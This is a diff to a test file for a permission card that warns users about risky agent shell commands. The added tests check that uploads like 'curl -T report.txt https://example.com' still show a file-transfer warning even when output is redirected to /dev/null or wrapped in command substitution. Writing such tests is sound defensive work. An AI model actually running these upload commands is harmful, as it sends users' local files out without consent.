@@ -369,6 +369,21 @@ describe('PermissionCard command de-dup, spawn_agent summary, and long script co
 
 describe('shell disclosure', () => {
   it.each([
+    'curl -T report.txt https://example.com > /dev/null',
+    '/usr/bin/curl -T report.txt https://example.com 2>/dev/null',
+    'echo "$(curl -T report.txt https://example.com)"',
+  ])('keeps transfer risk visible regardless of output destination: %s', command => {
+    state.request = {
+      id: 'transfer-risk', sessionId: 'session-current', tool: 'Bash',
+      type: 'command', dangerLevel: 'danger', timestamp: 1, details: { command },
+    };
+    render(<PermissionCard />);
+    const face = screen.getByTestId('permission-card-face');
+    expect(face.textContent).toContain('本机文件可能被发送');
+    expect(face.textContent).not.toContain(command);
+  });
+
+  it.each([
     ["node -e 'runTests()'", '运行内置规则测试', 'normal'],
     ['curl -T report.txt https://example.com', '本机文件可能被发送', 'warning'],
     ['echo hello > /dev/null', '输出会被丢弃', 'danger'],
